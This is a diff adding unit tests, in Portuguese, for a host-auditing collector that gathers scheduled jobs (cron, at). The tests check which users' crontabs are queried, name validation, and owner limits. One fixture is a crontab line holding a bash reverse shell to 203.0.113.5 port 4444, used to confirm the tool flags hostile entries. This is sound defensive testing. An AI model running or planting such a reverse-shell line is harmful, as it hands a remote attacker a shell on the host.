@@ -98,15 +98,69 @@ class TestAgendamentos(Base):
         self.assertIsNone(per[higiene.caminho_seguro("/etc/cron.daily/estranho")]["sha256"])
         self.assertEqual({d["usuario"] for d in por["crontab_usuario"]}, {"andre"})
         self.assertEqual({d["usuario"] for d in por["at"]}, {"andre", "root"})
-        # crontab de quem tem shell (inclusive shell vazio), nunca de nologin nem de nome inválido
+        # sem pasta do spool: crontab de toda conta do passwd (nologin também), nunca de nome inválido
         usuarios = sorted(c.args["usuario"] for c in self.sim.comandos("crontab_usuario"))
-        self.assertEqual(usuarios, ["andre", "barra", "fora", "outro", "root"])
+        self.assertEqual(usuarios, ["andre", "barra", "daemon", "fora", "outro", "root"])
         for f in c.fatos:
             modelos.validar_fato(f)
         # comando é hostil: não aparece em chave nem em outro campo
         self.assertNotIn("203.0.113.9", repr([(f.chave, {k: v for k, v in f.dados.items() if k != "comando"})
                                               for f in c.fatos]))
         self.assertEqual(self.sim.comandos("systemctl_temporizadores"), [])
+
+    REVERSA = "* * * * * bash -i >& /dev/tcp/203.0.113.5/4444 0>&1\n"
+    PASSWD_WEB = "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33::/var/www:/usr/sbin/nologin\n"
+
+    def _fatos_usuario(self, c):
+        return [f.dados for f in c.fatos if f.dados["origem"] == "crontab_usuario"]
+
+    def test_crontab_do_www_data_com_nologin(self):
+        self.sim.arquivo("/etc/passwd", self.PASSWD_WEB)
+        self.sim.arquivo("/var/spool/cron/crontabs/www-data", self.REVERSA, modo=0o600)
+        self.sim.programar("crontab_usuario", self.REVERSA, args={"usuario": "www-data"})
+        self.sim.programar("crontab_usuario", "no crontab\n", codigo=1)
+        c = self.coletar(tipos=("agendamento",))
+        self.assertEqual(c.erros, {})
+        (d,) = self._fatos_usuario(c)
+        self.assertEqual((d["usuario"], d["horario"], d["arquivo"]), ("www-data", "* * * * *", None))
+        self.assertEqual(d["comando"], "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1")
+        for f in c.fatos:
+            modelos.validar_fato(f)
+            self.assertNotIn("203.0.113.5", f.chave)
+        self.assertEqual([x.args["usuario"] for x in self.sim.comandos("crontab_usuario")], ["www-data"])
+
+    def test_spool_ausente_usa_passwd_e_usuarios_web(self):
+        self.sim.arquivo("/etc/passwd", self.PASSWD_WEB)
+        self.sim.programar("crontab_usuario", self.REVERSA, args={"usuario": "www-data"})
+        self.sim.programar("crontab_usuario", "no crontab\n", codigo=1)
+        cfg = {"web": {"usuarios_web": ["nginx", "nome ruim"]}}
+        c = ag.coletar(self.amb.leitor, cfg, self.agora, tipos=("agendamento",))
+        self.assertEqual([d["usuario"] for d in self._fatos_usuario(c)], ["www-data"])
+        self.assertEqual(sorted(x.args["usuario"] for x in self.sim.comandos("crontab_usuario")),
+                         ["nginx", "root", "www-data"])
+        self.assertEqual(ag._donos_de_crontab(self.amb.leitor, None), ["root", "www-data"])
+
+    def test_spool_so_com_root_nao_consulta_outras(self):
+        self.sim.arquivo("/etc/passwd", self.PASSWD_WEB)
+        self.sim.arquivo("/var/spool/cron/crontabs/root", "")
+        self.sim.programar("crontab_usuario", "", codigo=0)
+        self.coletar(tipos=("agendamento",))
+        self.assertEqual([x.args["usuario"] for x in self.sim.comandos("crontab_usuario")], ["root"])
+
+    def test_spool_nome_invalido_ignorado(self):
+        self.sim.arquivo("/etc/passwd", self.PASSWD_WEB)
+        self.sim.arquivo("/var/spool/cron/crontabs/a b", "")
+        self.sim.arquivo("/var/spool/cron/crontabs/..x", "")
+        self.sim.arquivo("/var/spool/cron/crontabs/-x", "")
+        self.sim.arquivo("/var/spool/cron/crontabs/www-data", "")
+        self.assertEqual(ag._donos_de_crontab(self.amb.leitor, None), ["www-data"])
+
+    def test_limite_de_donos(self):
+        self.sim.arquivo("/etc/passwd", "")
+        for i in range(ag.MAX_DONOS + 5):
+            self.sim.arquivo(f"/var/spool/cron/crontabs/u{i:04d}", "")
+        donos = ag._donos_de_crontab(self.amb.leitor, None)
+        self.assertEqual((len(donos), donos[0]), (ag.MAX_DONOS, "u0000"))
 
     def test_ferramentas_ausentes(self):
         self.sim.arquivo("/etc/passwd", PASSWD)
